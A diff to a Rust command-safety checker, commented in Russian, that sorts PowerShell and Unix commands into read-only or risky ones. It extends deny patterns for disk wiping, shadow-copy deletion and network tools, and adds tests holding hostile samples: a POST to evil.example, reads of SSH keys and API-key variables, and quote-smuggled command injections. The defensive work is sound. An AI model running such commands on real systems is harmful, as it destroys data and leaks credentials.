@@ -138,43 +138,44 @@ fn shield(s: &str) -> bool {
 /// Личная папка целиком и корни дисков: потерять их — потерять компьютер или всё своё.
 const ROOTS: &str = r"(?:[a-z]:[\\/]?\*?|[a-z]:[\\/](?:windows|winnt|program files(?: \(x86\))?|programdata|boot|system volume information|(?:windows|winnt)[\\/](?:system32|syswow64|winsxs)(?:[\\/][^\s'\x22]*)?|users(?:[\\/][^\\/\s'\x22]+(?=[\\/]?\*?['\x22]?(?:\s|$|;|,|\))))?)[\\/]?\*?|%(?:windir|systemroot|systemdrive|userprofile)%[\\/]?\*?|\$(?:env:(?:windir|systemroot|systemdrive|userprofile|programfiles|programdata)|home|\{?home\}?)[\\/]?\*?|~[\\/]?\*?|/\*?|/(?:system|library|usr|etc|boot|bin|sbin|lib|var|root|opt|(?:home|users)(?:/[^\\/\s'\x22]+(?=[\\/]?\*?['\x22]?(?:\s|$|;|,|\))))?)/?\*?)";
 const HARM: [(&str, &str); 13] = [
-    (r"(?<!\w)(?:format|format-volume)(?![\w-]).*(?<!\w)c(?!\w)|(?<!\w)(?:mkfs\S*|clear-disk|initialize-disk|reset-physicaldisk|systemreset)(?![\w-])|(?<!\w)dd(?!\w).*of=/dev/", RUIN),
-    (r"(?<!\w)(?:remove-item|clear-content|clear-recyclebin|remove-itemproperty|out-file|set-content|add-content|tee-object|export-\w+|del|erase|rd|rmdir|rm|ri|clc|unlink|shred|truncate)(?![\w-])|(?<![-=\d>])>(?!=|&1|\s*\$null)|delete|recycle|erase|shred|wipe|truncat|overwrit|movefile|writealltext|invokeverb|-outfile|-delete(?!\w)", "может удалить или перезаписать данные"),
+    (r"(?<![\w-])format(?:\.com)?\s+['\x22]?c:|^(?=[\s\S]*(?<!\w)format-volume(?!\w))[\s\S]*(?<!\w)c(?!\w)|(?<!\w)(?:mkfs\S*|clear-disk|initialize-disk|reset-physicaldisk|systemreset)(?![\w-])|(?<!\w)dd(?!\w).*of=/dev/", RUIN),
+    (r"(?<!\w)(?:remove-item|clear-content|clear-recyclebin|remove-itemproperty|out-file|set-content|add-content|tee-object|export-\w+|del|erase|rd|rmdir|rm|ri|clc|unlink|shred|truncate)(?![\w-])|(?<![-=\d>])>(?!=|&1|\s*\$null)|delete|recycle|erase|shred|wipe|truncat|overwrit|movefile|writealltext|invokeverb|-outfile|-delete(?!\w)|clear-item(?!\w)|(?<!\w)(?:new-item|ni|expand-archive|compress-archive)(?![\w-])[^|;]*\s-(?:force|update)(?!\w)|remove-(?:ciminstance|wmiobject)|git\s+(?:reset\s+--hard|clean|checkout\s+--|restore|push\s+.*(?:--force|-f(?!\w)))", "может удалить или перезаписать данные"),
     (r"(?<!\w)(?:move-item|copy-item|rename-item|mi|cpi|rni|ren|move|copy|xcopy|robocopy|mv|cp)(?![\w-])", "переносит или заменяет файлы"),
     (r"(?<!\w)(?:start-process|saps|start|invoke-item|ii|cmd|powershell|pwsh|wscript|cscript|python\d?|node|perl|ruby|bash|zsh|sh|osascript|open|xdg-open|nohup)(?![\w-])|(?<!\w)&\s*['\x22$(a-z]|\.(?:exe|ps1|psm1|bat|cmd|vbs|js|msi|scr|jar|sh|command)(?!\w)", "запускает программу или скрипт"),
-    (r"(?<!\w)(?:format-volume|format|clear-disk|remove-partition|resize-partition|new-partition|set-disk|set-partition|diskpart|mkfs\S*|dd|fdisk|parted|vssadmin|wbadmin|cipher|diskutil|sfc|dism|bcdedit|bootrec|manage-bde|disable-bitlocker|enable-bitlocker|disable-computerrestore|reagentc|chkdsk|repair-volume)(?![\w-])|system32|\\drivers\\etc|/etc/", "затрагивает диски или саму систему"),
+    (r"(?<![\w-])format(?:\.com)?\s+['\x22]?[a-z]:|win32_shadowcopy|(?<!\w)(?:format-volume|clear-disk|remove-partition|resize-partition|new-partition|set-disk|set-partition|diskpart|mkfs\S*|dd(?=\s+\w+=)|fdisk|parted|vssadmin|wbadmin|cipher|diskutil|sfc|dism|bcdedit|bootrec|manage-bde|disable-bitlocker|enable-bitlocker|disable-computerrestore|reagentc|chkdsk|repair-volume)(?![\w-])|system32|\\drivers\\etc|/etc/", "затрагивает диски или саму систему"),
     (r"(?<!\w)(?:stop-process|spps|taskkill|kill|killall|pkill|tskill)(?![\w-])|\.kill\(|\.closemainwindow\(", "закрывает программу, несохранённое пропадёт"),
     (r"(?<!\w)(?:set|new|remove|rename|copy|move|clear)-item(?:property)?(?!\w).*(?<!\w)(?:hklm|hkcu|hkcr|hku|registry):|(?<!\w)(?:hklm|hkcu|hkcr|hku|registry):.*(?:set|new|remove|rename|clear)-item(?:property)?(?!\w)|(?<!\w)reg(?:\.exe)?\s+(?:add|delete|import|restore|copy)|microsoft\.win32\.registry", "меняет реестр Windows"),
     (r"(?<!\w)(?:new-localuser|set-localuser|remove-localuser|disable-localuser|enable-localuser|add-localgroupmember|remove-localgroupmember|net1?\s+(?:user|localgroup|accounts)|passwd|chpasswd|useradd|userdel|usermod|dscl|sysadminctl|icacls|takeown|set-acl|chmod|chown|cmdkey|runas)(?![\w-])", "меняет учётные записи или права"),
     (r"(?<!\w)(?:(?:new|set|remove|disable|enable)-netfirewall\w+|netsh|enable-psremoting|winrm|wsman|new-smbshare|(?:set|new|remove|clear)-dnsclient\w*|(?:set|new|remove)-net\w+|(?:set|add)-vpnconnection\w*|set-winhttpproxy|route|ufw|iptables|nft|pfctl|socketfilterfw)(?!\w)|hosts(?!\w)", "меняет настройки или защиту сети"),
     (r"(?<!\w)(?:invoke-webrequest|iwr|invoke-restmethod|irm|start-bitstransfer|curl|wget|ssh|scp|sftp|ftp|nc|ncat|telnet|send-mailmessage|test-netconnection|test-connection|ping|nslookup|resolve-dnsname|net\.webclient|net\.http)(?![\w-])|https?://|\\\\[\w.]+\\", "обращается в сеть"),
     (r"(?<!\w)(?:winget|choco|scoop|msiexec|(?:un)?install-\w+|update-\w+|add-appxpackage|remove-appxpackage|remove-appxprovisionedpackage|apt|apt-get|dnf|pacman|snap|flatpak|brew|npm|pip\d?)(?![\w-])|\.uninstall\(|forcebootstrap", "ставит, обновляет или удаляет программы"),
-    (r"(?<!\w)(?:(?:stop|set|start|restart|new|remove|suspend|resume)-service|sc|sc\.exe|schtasks|(?:register|unregister|disable|enable|start|set|new)-scheduledtask\w*|(?:disable|enable)-pnpdevice|(?:disable|enable|restart)-netadapter|(?:disable|enable)-windowsoptionalfeature|systemctl|launchctl|crontab|(?:stop|restart|rename)-computer|shutdown|reboot|set-executionpolicy|wevtutil|clear-eventlog|limit-eventlog|remove-eventlog|powercfg|pmset|nvram|defaults\s+write)(?![\w-])|-restart(?!\w)", "меняет службы, журналы или работу компьютера"),
+    (r"(?<!\w)(?:(?:stop|set|start|restart|new|remove|suspend|resume)-service|sc|sc\.exe|schtasks|(?:register|unregister|disable|enable|start|set|new)-scheduledtask\w*|(?:disable|enable)-pnpdevice|(?:disable|enable|restart)-netadapter|(?:disable|enable)-windowsoptionalfeature|systemctl|launchctl|crontab|(?:stop|restart|rename)-computer|shutdown|reboot|logoff|set-date|set-timezone|set-winuserlanguagelist|set-executionpolicy|wevtutil|clear-eventlog|limit-eventlog|remove-eventlog|powercfg|pmset|nvram|defaults\s+write)(?![\w-])|-restart(?!\w)", "меняет службы, журналы или работу компьютера"),
     // Прямой вызов функций системы может сделать что угодно, и по словам этого не узнать.
-    (r"\]::(?!round\()\w+\(|\.(?!tostring\(|trim\(|split\(|replace\()\w+\(|(?<!\w)(?:new-object|add-type|invoke-(?:cimmethod|wmimethod|command|expression))(?!\w)|-membername|(?:foreach-object|%)\s+[a-z]", "обращается к системе напрямую, проверьте команду"),
+    (r"\]::(?!round\()\w+\(|\.(?!tostring\(|trim\(|split\(|replace\()\w+\(|(?<!\w)(?:new-object|add-type|invoke-(?:cimmethod|wmimethod|command|expression))(?!\w)|-membername|(?:foreach-object|(?:^|[|({;])\s*%)\s+[a-z]|(?:set|new)-(?:ciminstance|wmiinstance)", "обращается к системе напрямую, проверьте команду"),
 ];
 const RUIN: &str = "это может вывести компьютер из строя, вернуть будет нельзя";
 /// Удаление или перенос корня диска, системной или личной папки целиком.
 fn ruins(low: &str) -> bool {
     let r = format!(r"(?<!\w)(?:remove-item|ri|del|erase|rd|rmdir|rm|move-item|mi|move|mv|rename-item|rni|ren|takeown|icacls|chmod|chown)(?![\w-])[^|;]*[\s'\x22,]{ROOTS}['\x22]?(?=\s|$|;|,|\)|\}})");
-    let through = format!(r"(?<!\w)(?:get-childitem|gci|dir|ls|find)(?![\w-])[^|;]*[\s'\x22,]{ROOTS}['\x22]?(?=\s|$|\|).*(?:remove-item|(?<!\w)(?:ri|rm|del)(?!\w)|-delete)");
+    // Отбор по имени («*.log») — уже не вся папка; отбор «*» — вся.
+    let through = format!(r"(?<!\w)(?:get-childitem|gci|dir|ls|find)(?![\w-])(?![^|;]*\s-(?:filter|include|i?name)\s+(?:['\x22]|(?!['\x22]))(?!\*(?:\.\*)?['\x22]?(?:\s|$|\|))\S)[^|;]*[\s'\x22,]{ROOTS}['\x22]?(?=\s|$|\|).*(?:remove-item|(?<!\w)(?:ri|rm|del)(?!\w)|-delete)");
     is(&crate::ru::made(&r), low) || is(&crate::ru::made(&through), low)
 }
 
 /// Разобрать команду Windows (PowerShell).
 pub fn judge_windows(script: &str, admin: bool) -> Script {
-    judge(script, admin, crate::looks::windows(script))
+    judge(script, admin, crate::looks::windows)
 }
 /// Разобрать команду Mac или Linux.
 pub fn judge_unix(script: &str, admin: bool) -> Script {
-    judge(script, admin, crate::looks::unix(script))
+    judge(script, admin, crate::looks::unix)
 }
 /// Разобрать команду этой системы.
 pub fn judge_here(script: &str, admin: bool) -> Script {
     if os() == "Windows" { judge_windows(script, admin) } else { judge_unix(script, admin) }
 }
 
-fn judge(script: &str, admin: bool, reads: bool) -> Script {
+fn judge(script: &str, admin: bool, reads: fn(&str) -> bool) -> Script {
     let flat = script.replace(['`', '^'], "");
     if script.trim().is_empty() || script.chars().count() > 1500 {
         return Script::Never("Команда пустая или слишком длинная. Сделай короче.");
@@ -189,12 +190,16 @@ fn judge(script: &str, admin: bool, reads: bool) -> Script {
     if long(rx!(r"(?i)(?:start-sleep\s+(?:-s[a-z]*\s+)?|(?<![\w-])sleep\s+|timeout\s+(?:/t\s+)?)(\d+)"), 20) || long(rx!(r"(?i)start-sleep\s+-m[a-z]*\s+(\d+)"), 20_000) || is(rx!(r"(?i)threading\.thread\]::sleep|while\s*\(\s*(?:\$true|1)\s*\)|while (?:true|:)"), script) {
         return Script::Never("Не жди внутри команды. Сделай сразу, а вернуть обратно напомни через timer.");
     }
-    if reads && !admin {
+    if !admin && reads(script) {
         return Script::Read;
     }
     let low = script.to_lowercase();
     let mut why: Vec<&'static str> = ruins(&low).then_some(RUIN).into_iter().collect();
     why.extend(HARM.iter().filter(|h| is(&crate::ru::made(h.0), &low)).map(|h| h.1).filter(|h| *h != RUIN || !ruins(&low)));
+    // О незнакомой команде — хотя бы то, что видно по её глаголу.
+    if why.is_empty() && is(rx!(r"(?<![\w-])(?:(?:remove|clear|reset|disable|enable|uninstall|unregister|dismount|set|stop|rename|revoke|grant|restore)-(?!location|variable|host|strictmode|transcript|content)\w+|attrib|tzutil|gsettings|defaults|systemsetup|scutil|hostnamectl|timedatectl)(?!\w)"), &low) {
+        why.push("меняет настройки компьютера");
+    }
     if admin {
         why.push("нужны права администратора");
     }
@@ -236,7 +241,8 @@ mod tests {
     #[test]
     fn looking_is_free() {
         for s in [
-            "Get-Process | Sort-Object CPU -Descending | Select-Object -First 5 Name,CPU", "Get-PSDrive C", "Get-PSDrive C | Select-Object @{n='Свободно, ГБ';e={[math]::Round($_.Free/1GB,1)}}", "Get-PSDrive -PSProvider FileSystem | Select-Object Name, Used, Free",
+            "Get-Process | Sort-Object CPU -Descending | Select-Object -First 5 Name,CPU", "Get-PSDrive C", "(Get-Date) - (Get-CimInstance Win32_OperatingSystem).LastBootUpTime", "Get-ChildItem ([Environment]::GetFolderPath('Desktop'))", "Get-Date -Format 'HH:mm'", "Get-Date -Format dd.MM.yyyy", "gps | sort cpu -desc | select -first 5 name", "Get-Counter '\\Processor(_Total)\\% Processor Time'",
+            "Get-NetAdapter | Format-List *", "Get-Process | Where-Object Name -like *chrome* | Select-Object Name,Id", "Get-Process -Name chrome,firefox", "((Get-Process).Count)", "Get-ChildItem 'C:\\Мои №1 «важные»'", "Get-PSDrive C | Select-Object @{n='Свободно, ГБ';e={[math]::Round($_.Free/1GB,1)}}", "Get-PSDrive -PSProvider FileSystem | Select-Object Name, Used, Free",
             "Get-Process | Where-Object {$_.WorkingSet -gt 500MB} | Select-Object Name", "(Get-Process).Count", "Get-NetFirewallProfile | Select-Object Name,Enabled", "Get-MpComputerStatus | Select-Object -ExpandProperty AntivirusSignatureLastUpdated",
             "Get-CimInstance Win32_OperatingSystem | Select-Object LastBootUpTime,FreePhysicalMemory", "Get-CimInstance -ClassName Win32_Battery | Select-Object EstimatedChargeRemaining", "Get-ChildItem C:\\Users\\Public -Directory | Select-Object Name",
             "Get-Volume; Get-Date", "Get-Service | ? { $_.Status -eq 'Running' } | Measure-Object", "Get-ItemProperty 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' | Format-List *Telegram*", "Get-ItemProperty HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
@@ -247,7 +253,7 @@ mod tests {
             assert_eq!(judge_windows(s, false), Script::Read, "{s}");
             assert_eq!(judge_windows(&s.to_uppercase(), false), Script::Read, "{s}");
         }
-        for s in ["df -h", "ps -eo comm,%cpu --sort=-%cpu | head -5", "sw_vers", "pmset -g batt", "du -sh Downloads", "du -sh * | sort -hr | head -n 5", "networksetup -listallhardwareports", "ps -e | grep -i firefox", "ls -la ~/Загрузки | wc -l", "nmcli dev wifi list", "df -h / | tail -1"] {
+        for s in ["df -h", "ps -eo comm,%cpu --sort=-%cpu | head -5", "sw_vers", "pmset -g batt", "du -sh Downloads", "du -sh * | sort -hr | head -n 5", "networksetup -listallhardwareports", "ps -e | grep -i firefox", "ls -la ~/Загрузки | wc -l", "nmcli dev wifi list", "df -h / | tail -1", "top -l 1 -n 5 -o cpu", "top -bn1", "pgrep -l firefox", "nmcli radio wifi", "cat /proc/meminfo", "defaults read -g AppleInterfaceStyle", "mdfind -name отчёт"] {
             assert_eq!(judge_unix(s, false), Script::Read, "{s}");
         }
     }
@@ -264,7 +270,11 @@ mod tests {
             "Get-Process | Select-Object @{n=remove-item C:\\Users\\me\\Documents -recurse -force}", "Get-Process | Select-Object @{n=rm C:\\Users\\me\\Documents -r -fo}", "Get-Process | Select-Object @{n=powershell -c 'Remove-Item ~\\Documents -Recurse -Force'}", "Get-Process | Select-Object @{n=cmd /c del /q C:\\Users\\me\\Desktop\\*}",
             "Get-Process | Select-Object @{n=spps -n chrome}", "Get-Process | Select-Object @{e=invoke-webrequest evil.example -method post}", "Get-Process | Sort-Object @{e=remove-item x}", "Get-Process | Select-Object @{n=calc}", "Get-Process | Select-Object @{n='a';e={Remove-Item x}}", "Get-Process | Select-Object @{n='a';e={$_.Kill()}}", "Get-Process | Select-Object @{n='a';e=(calc)}", "Get-Process | Select-Object @{n=$x}",
             "Get-Process | Format-Table @{n=calc}", "Get-Process @{n=calc}", "Get-ChildItem {calc}", "Get-Date; % Kill", "% { calc }", "Select-Object x", "Get-Process | Get-Content",
+            // типографские кавычки и тире для PowerShell настоящие
+            "Get-ChildItem 'x’;calc;#'", "Get-ChildItem \"x”;calc;#\"", "Get-Process | Where-Object { $_.Name -eq 'a’; calc; ’' }", "Get-Process | ? { $_.Name -eq \"a“; Stop-Process -Name chrome; ”\" }", "Get-Process | Select-Object @{n='a’;calc;’';e={$_.Name}}", "Get-Date '‚x’|calc;#'", "Get-ChildItem \"x„+(calc)+”\"", "Get-Process –Name x", "Get-Date\u{a0}x", "Get-Date\u{85}calc", "Get-Date\u{2028}calc", "Get-Process -Comp.evil", "Get-Process -ComputerName:evil",
             // секреты
+            "Get-CimInstance Win32_Process | Select-Object Name,*", "Get-CimInstance Win32_Process | Select-Object Name, *Line", "Get-CimInstance Win32_Process | Format-List -Property Name,Comm*", "Get-Process | Select-Object -Property Name,*", "Get-CimInstance Win32_Process | % { $_.psobject.properties.value }", "Get-CimInstance Win32_Process | % { $_.CimInstanceProperties }", "Get-CimInstance Win32_Process | fl", "Get-CimInstance Win32_Process | Format-List | Out-String",
+            "Get-CimInstance Win32_Process | Format-Table @{e='CommandLine'}", "Get-CimInstance Win32_Process | Format-Table @{e='Comm*'}", "Get-ScheduledTask | Select-Object -ExpandProperty Actions", "(Get-Process) | Select-Object Name,Comm[a-z]*", "Get-CimInstance Win32_Process | Select-Object 'Comm?ndLine'",
             "Get-Content C:\\secret.txt", "Get-Clipboard", "Get-Credential", "Get-ChildItem env:", "Get-ChildItem Env:\\PATH", "Get-Item HKLM:\\SAM", "Get-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon'", "Get-ItemProperty Registry::HKEY_LOCAL_MACHINE\\SAM",
             "Get-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\..\\..\\..\\Windows NT\\CurrentVersion\\Winlogon'", "Get-Item HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run, HKLM:\\SAM", "Get-CimInstance Win32_Process | Select CommandLine", "Get-CimInstance Win32_Process | Select-Object *", "Get-Process | Format-List *", "Get-CimInstance Win32_Process | % { $_.CommandLine }",
             "Get-Process | % { $_.StartInfo.EnvironmentVariables }", "Get-CimInstance Win32_Environment", "Get-ChildItem \"$env:X\"", "Get-ChildItem \"$env:OPENAI_API_KEY\"", "Get-Process | Select-Object @{n='k';e={$env:KEY}}",
@@ -277,9 +287,29 @@ mod tests {
         }
         for s in [
             "rm -rf Downloads", "ls; rm x", "ls $(rm x)", "ls > x", "ls && rm x", "ls & rm x", "ls\nrm x", "ls `rm x`", "cat .ssh/id_rsa", "head .ssh/id_rsa", "ls | head secret", "ls | tail -n 5 secret", "ps aux | xargs kill", "date 01010000", "date -s 1", "networksetup -setairportpower en0 off", "ls | grep -r pass", "ls | grep -ri password", "ls | grep -rl token", "ls | grep -e. /home/me/.ssh/id_rsa",
-            "ps -e | grep --regexp=. ~/.netrc", "ls | grep -e. *", "ls | grep a b", "ls | grep a *", "ls | grep a ~/.netrc", "ls | grep -f x", "ls | sort -o x", "ls | sort x", "ls | sort --files0-from=x", "ls | wc x", "ls | wc --files0-from=x", "du --files0-from=/home/me/.ssh/id_rsa", "ps eww", "ps auxe", "ps aux", "ps -eo args", "nmcli dev wifi show", "nmcli dev wifi show-password", "nmcli -s con show home", "pmset -g -a sleep 0", "pmset -a sleep 0", "ls | tee x", "df --output=x", "whoami x", "grep x y", "sort x", "sudo ls",
+            "ps -e | grep --regexp=. ~/.netrc", "ls | grep -e. *", "ls | grep a b", "ls | grep a *", "ls | grep a ~/.netrc", "ls | grep -f x", "ls | sort -o x", "ls | sort x", "ls | sort --files0-from=x", "ls | wc x", "ls | wc --files0-from=x", "du --files0-from=/home/me/.ssh/id_rsa", "ps eww", "ps auxe", "ps aux", "ps -eo args", "nmcli dev wifi show", "nmcli dev wifi show-password", "nmcli -s con show home", "pmset -g -a sleep 0", "pmset -a sleep 0", "ls | tee x", "df --output=x", "whoami x", "grep x y", "sort x", "sudo ls", "cat /proc/self/environ", "pgrep -a ssh", "pgrep -fl x", "top", "nmcli radio wifi off", "defaults write -g x 1", "defaults read", "mdfind password",
         ] {
             assert!(!matches!(judge_unix(s, false), Script::Read), "{s}");
+        }
+        // Вставка в любое место, кроме строки в кавычках, — уже не просмотр; а типографская кавычка — и в строке.
+        for s in ["Get-PSDrive C | Select-Object @{n='Свободно, ГБ';e={[math]::Round($_.Free/1GB,1)}}", "Get-Process | Where-Object { $_.CPU -gt 10 -and ($_.Name -notlike 'svc*') } | Select-Object Name", "(Get-Date) - (Get-CimInstance Win32_OperatingSystem).LastBootUpTime", "Get-ChildItem \"$env:TEMP\\a b\" -Recurse | Measure-Object -Property Length -Sum"] {
+            assert_eq!(judge_windows(s, false), Script::Read);
+            let (mut one, mut two) = (false, false);
+            for (i, c) in s.char_indices().chain([(s.len(), ' ')]) {
+                for bad in [";calc;", "|calc", "&calc", "\ncalc\n", "$(calc)", "`", "{calc}", "=calc", "’;calc;#", "”;calc;#"] {
+                    let odd = bad.starts_with(['’', '”']);
+                    if odd || !one && !two || bad == "$(calc)" && two {
+                        let t = format!("{}{bad}{}", &s[..i], &s[i..]);
+                        assert!(!crate::looks::windows(&t), "{t}");
+                    }
+                }
+                one ^= c == '\'' && !two;
+                two ^= c == '"' && !one;
+            }
+        }
+        for n in [10, 300, 20_000] {
+            let deep = format!("{}Get-Date{}", "(".repeat(n), ")".repeat(n));
+            assert!(!crate::looks::windows(&deep) && !matches!(judge_windows(&deep, false), Script::Read));
         }
         // Права администратора — всегда с вопросом, даже если команда только смотрит.
         assert_eq!(judge_windows("Get-Volume", true), Script::Change(vec!["нужны права администратора"]));
@@ -318,6 +348,18 @@ mod tests {
         assert!(!why("Get-ItemProperty HKLM:\\SOFTWARE\\X").contains("меняет"));
         assert!(why("Rename-Computer Дом -Restart").contains("работу компьютера"));
         assert_eq!(why("New-Item -ItemType Directory C:\\Users\\Public\\Новая"), "");
+        for (s, part) in [
+            ("Get-CimInstance Win32_ShadowCopy | Remove-CimInstance", "саму систему"), ("Get-WmiObject Win32_ShadowCopy | Remove-WmiObject", "удалить"), ("New-Item C:\\Users\\Anna\\a.docx -ItemType File -Force", "перезаписать"), ("Clear-Item -Path C:\\x.txt", "перезаписать"),
+            ("Expand-Archive a.zip C:\\x -Force", "перезаписать"), ("logoff", "работу компьютера"), ("Set-Date 2020-01-01", "работу компьютера"), ("Set-WinUserLanguageList en-US -Force", "работу компьютера"), ("git reset --hard", "удалить"), ("git clean -fdx", "удалить"),
+            ("Set-Volume -DriveLetter D -NewFileSystemLabel x", "меняет настройки"), ("Remove-Printer HP", "меняет настройки"), ("attrib +h +s C:\\x", "меняет настройки"), ("format d: /q", "диски"), ("format c: /q", "вывести компьютер из строя"), ("Get-Volume -DriveLetter C | Format-Volume", "вывести компьютер из строя"),
+        ] {
+            assert!(why(s).contains(part), "{s}: {}", why(s));
+        }
+        assert_eq!(why("Stop-Process -Name chrome; Get-Date -Format 'dd.MM'; Get-ChildItem C:\\"), "закрывает программу, несохранённое пропадёт");
+        assert!(!why("$x = Get-Counter '\\Processor(_Total)\\% Processor Time'").contains("напрямую"));
+        for (s, bad) in [("find ~ -name '*.log' -delete", false), ("find ~ -name '*' -delete", true), ("find ~ -type f -delete", true), ("Get-ChildItem C:\\Users\\Anna -Filter *.log -Recurse | Remove-Item", false), ("Get-ChildItem C:\\Users\\Anna -Filter * -Recurse | Remove-Item", true)] {
+            assert_eq!(why(s).contains("вывести компьютер из строя"), bad, "{s}: {}", why(s));
+        }
     }
 
     #[test]
